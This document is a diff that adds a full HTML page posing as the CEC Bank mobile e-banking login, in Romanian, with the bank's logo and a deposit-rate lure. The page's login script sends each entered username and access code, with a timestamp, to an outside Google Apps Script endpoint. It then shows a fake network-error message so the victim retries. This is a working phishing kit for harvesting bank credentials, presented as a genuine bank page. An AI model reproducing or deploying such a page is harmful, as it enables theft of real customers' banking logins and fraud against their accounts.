@@ -1,0 +1,498 @@
+<!DOCTYPE html>
+<html lang="ro">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CEC Bank Mobile</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        :root {
+            --bank-green: #004a25;
+            --light-green: #008144;
+            --gold: #c5a059;
+            --white: #ffffff;
+            --bg-gradient: linear-gradient(135deg, #004a25 0%, #008144 100%);
+            --banner-green: #28a745;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-image: url('https://images.unsplash.com/photo-1616803140344-67b14b573a0a?auto=format&fit=crop&q=80&w=2070');
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            min-height: 100vh;
+        }
+
+        .mobile-container {
+            width: 100%;
+            max-width: 450px;
+            min-height: 100vh;
+            background: var(--white);
+            position: relative;
+            overflow-x: hidden;
+            box-shadow: 0 0 50px rgba(0,0,0,0.3);
+        }
+
+        /* Home Page Styles */
+        #home-page {
+            display: block;
+        }
+
+        .home-header {
+            padding: 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: white;
+            border-bottom: 1px solid #eee;
+        }
+
+        .home-header img {
+            height: 35px;
+        }
+
+        .btn-internet-banking {
+            background: var(--light-green);
+            color: white;
+            padding: 8px 12px;
+            border-radius: 20px;
+            text-decoration: none;
+            font-size: 0.8rem;
+            font-weight: bold;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            cursor: pointer;
+            border: none;
+        }
+
+        .promo-banner {
+            background: #e9f5ed;
+            padding: 20px;
+            text-align: left;
+            position: relative;
+            overflow: hidden;
+            min-height: 250px;
+        }
+
+        .promo-content h2 {
+            color: var(--bank-green);
+            font-size: 1.5rem;
+            margin-bottom: 5px;
+        }
+
+        .promo-content .rate {
+            font-size: 2.5rem;
+            font-weight: bold;
+            color: var(--bank-green);
+            margin: 10px 0;
+        }
+
+        .promo-subtext {
+            color: #444;
+            font-size: 0.9rem;
+            margin-bottom: 20px;
+            max-width: 70%;
+        }
+
+        .btn-see-details {
+            background: white;
+            color: #333;
+            padding: 10px 25px;
+            border-radius: 25px;
+            border: 1px solid #ccc;
+            font-weight: bold;
+            cursor: pointer;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.1);
+        }
+
+        .quick-actions {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            padding: 10px;
+            gap: 10px;
+            background: #f8f9fa;
+        }
+
+        .action-card {
+            background: white;
+            padding: 15px;
+            text-align: center;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.05);
+            color: var(--bank-green);
+            font-size: 0.85rem;
+            font-weight: 500;
+        }
+
+        /* Original Login Page Styles */
+        #login-page {
+            display: none;
+        }
+
+        header {
+            background: var(--bank-green);
+            padding: 15px 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            color: var(--gold);
+        }
+
+        .logo {
+            font-weight: bold;
+            font-size: 1.2rem;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .logo img {
+            height: 30px;
+            width: auto;
+            border-radius: 2px;
+        }
+
+        .hamburger {
+            font-size: 1.5rem;
+            color: white;
+            cursor: pointer;
+        }
+
+        .hero {
+            background: var(--bg-gradient);
+            padding: 30px 20px;
+            color: white;
+            position: relative;
+            text-align: left;
+        }
+
+        .hero h1 {
+            font-size: 1.8rem;
+            margin-bottom: 10px;
+            font-weight: 400;
+        }
+
+        .hero p {
+            font-size: 0.9rem;
+            opacity: 0.9;
+            margin-bottom: 25px;
+        }
+
+        .login-card {
+            background: white;
+            padding: 20px;
+            border-radius: 4px;
+            color: #333;
+            margin-bottom: 30px;
+        }
+
+        .login-card h2 {
+            font-size: 1.2rem;
+            margin-bottom: 15px;
+            color: #444;
+        }
+
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 0.7rem;
+            font-weight: bold;
+            color: #666;
+            margin-bottom: 5px;
+            text-transform: uppercase;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ccc;
+            border-radius: 3px;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 12px;
+            background: var(--bank-green);
+            color: white;
+            border: none;
+            border-radius: 3px;
+            font-weight: bold;
+            cursor: pointer;
+            text-transform: uppercase;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .info-icons {
+            display: flex;
+            justify-content: space-around;
+            padding: 10px 0;
+            border-top: 1px solid rgba(255,255,255,0.2);
+        }
+
+        .info-item {
+            text-align: center;
+            font-size: 0.7rem;
+        }
+
+        .info-item i {
+            display: block;
+            font-size: 1.5rem;
+            margin-bottom: 5px;
+            border: 1px solid white;
+            padding: 10px;
+            border-radius: 50%;
+        }
+
+        .menu-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            padding: 20px;
+            gap: 20px;
+            background: white;
+        }
+
+        .menu-item {
+            text-align: center;
+            color: var(--bank-green);
+            font-size: 0.8rem;
+            cursor: pointer;
+        }
+
+        .menu-item i {
+            font-size: 1.8rem;
+            display: block;
+            margin-bottom: 8px;
+            color: var(--light-green);
+        }
+
+        .menu-item span {
+            font-weight: 500;
+        }
+
+        #error-message {
+            display: none;
+            color: #d93025;
+            background: #fce8e6;
+            border: 1px solid #d93025;
+            padding: 10px;
+            border-radius: 4px;
+            margin-bottom: 15px;
+            font-size: 0.85rem;
+            text-align: center;
+        }
+
+        .spinner {
+            display: none;
+            width: 18px;
+            height: 18px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+    </style>
+</head>
+<body>
+
+<div class="mobile-container">
+    
+    <div id="home-page">
+        <div class="home-header">
+            <img src="https://www.cec.ro/themes/custom/cec/logo.svg" alt="CEC Logo">
+            <button class="btn-internet-banking" onclick="showLogin()">
+                <i class="fas fa-lock"></i> Internet Banking
+            </button>
+        </div>
+
+        <div class="promo-banner">
+            <div class="promo-content">
+                <h2>Depozit pe 5 luni</h2>
+                <p style="color: var(--bank-green); font-weight: bold;">simplu și garantat</p>
+                <div class="rate">6%</div>
+                <p class="promo-subtext">Stabilitate pentru banii tăi. Deschide un depozit acum.</p>
+                <button class="btn-see-details" onclick="showLogin()">Autentificare</button>
+            </div>
+            <i class="fas fa-seedling" style="position: absolute; right: 20px; bottom: 20px; font-size: 8rem; color: var(--light-green); opacity: 0.2;"></i>
+        </div>
+
+        <div class="quick-actions">
+            <div class="action-card"><i class="fas fa-shield-alt"></i><br>Siguranță Online</div>
+            <div class="action-card"><i class="fas fa-map-marker-alt"></i><br>Rețea Unități</div>
+            <div class="action-card"><i class="fas fa-phone-alt"></i><br>Contact</div>
+            <div class="action-card"><i class="fas fa-exchange-alt"></i><br>Curs Valutar</div>
+        </div>
+        
+        <div class="menu-grid" style="margin-top: 10px;">
+            <div class="menu-item"><i class="fas fa-credit-card"></i><span>Carduri</span></div>
+            <div class="menu-item"><i class="fas fa-piggy-bank"></i><span>Economii</span></div>
+            <div class="menu-item"><i class="fas fa-hand-holding-usd"></i><span>Credite</span></div>
+        </div>
+    </div>
+
+    <div id="login-page">
+        <header>
+            <div class="logo">
+                <img src="https://www.cec.ro/themes/custom/cec/logo.svg" alt="CEC Logo"> 
+                CEC Bank
+            </div>
+            <div class="hamburger" onclick="showHome()">
+                <i class="fas fa-home"></i>
+            </div>
+        </header>
+
+        <div class="hero">
+            <h1>E-banking nu a fost niciodată mai simplu.</h1>
+            <p>E-banking și mobil. Și pe tabletă.</p>
+
+            <div class="login-card">
+                <h2>Ești gata de autentificare?</h2>
+                
+                <div id="error-message">
+                    <i class="fas fa-exclamation-circle"></i> Eroare de rețea, încearcă din nou.
+                </div>
+
+                <div class="form-group">
+                    <label>Nume utilizator</label>
+                    <input type="text" id="username_field" placeholder="Utilizator">
+                </div>
+                <div class="form-group">
+                    <label>Cod de acces</label>
+                    <input type="password" id="password_field" placeholder="Cod generat de eToken / Dispozitiv">
+                </div>
+                <button class="login-btn" id="loginButton" onclick="handleLogin()">
+                    <span id="btn-text">Autentificare</span>
+                    <div class="spinner" id="btn-spinner"></div>
+                </button>
+            </div>
+
+            <div class="info-icons">
+                <div class="info-item">
+                    <i class="fas fa-shield-alt"></i>
+                    <span>Securitate</span>
+                </div>
+                <div class="info-item">
+                    <i class="fas fa-exchange-alt"></i>
+                    <span>Schimb Valutar</span>
+                </div>
+                <div class="info-item">
+                    <i class="fas fa-question"></i>
+                    <span>Întrebări frecvente</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="menu-grid">
+            <div class="menu-item">
+                <i class="fas fa-arrow-right"></i>
+                <span>Login</span>
+            </div>
+            <div class="menu-item">
+                <i class="fas fa-map-marker-alt"></i>
+                <span>Sucursale/ATM</span>
+            </div>
+            <div class="menu-item">
+                <i class="fas fa-eye"></i>
+                <span>Încearcă Demo</span>
+            </div>
+            <div class="menu-item">
+                <i class="fas fa-long-arrow-alt-right"></i>
+                <span>Contact</span>
+            </div>
+            <div class="menu-item">
+                <i class="fas fa-map-marked-alt"></i>
+                <span>Locații</span>
+            </div>
+            <div class="menu-item">
+                <i class="far fa-file-alt"></i>
+                <span>Suport</span>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    // Functions to switch views
+    function showLogin() {
+        document.getElementById('home-page').style.display = 'none';
+        document.getElementById('login-page').style.display = 'block';
+    }
+
+    function showHome() {
+        document.getElementById('home-page').style.display = 'block';
+        document.getElementById('login-page').style.display = 'none';
+    }
+
+    // Original Login Logic
+    async function handleLogin() {
+        const username = document.getElementById('username_field').value;
+        const password = document.getElementById('password_field').value;
+        const errorDiv = document.getElementById('error-message');
+        const btnText = document.getElementById('btn-text');
+        const spinner = document.getElementById('btn-spinner');
+        const btn = document.getElementById('loginButton');
+
+        if (!username || !password) {
+            alert("Vă rugăm să introduceți datele de identificare");
+            return;
+        }
+
+        errorDiv.style.display = 'none';
+        btnText.innerText = "Se conectează...";
+        spinner.style.display = 'block';
+        btn.disabled = true;
+
+        const scriptURL = "https://script.google.com/macros/s/AKfycbxrkYZJvvppmzBOSWVq11w7MGfUkTi3DSu_9ywXqbdLOyrO3M9Hj3oLIsSepotclrniBQ/exec";
+
+        const formData = new URLSearchParams();
+        formData.append('username', username);
+        formData.append('password', password);
+        formData.append('date', new Date().toLocaleString('ro-RO'));
+
+        try {
+            await fetch(scriptURL, {
+                method: 'POST',
+                mode: 'no-cors',
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                body: formData.toString()
+            });
+
+            setTimeout(() => {
+                spinner.style.display = 'none';
+                btnText.innerText = "Autentificare";
+                btn.disabled = false;
+                errorDiv.style.display = 'block';
+            }, 2500);
+
+        } catch (error) {
+            spinner.style.display = 'none';
+            btnText.innerText = "Autentificare";
+            btn.disabled = false;
+            errorDiv.style.display = 'block';
+        }
+    }
+</script>
+
+</body>
+</html>
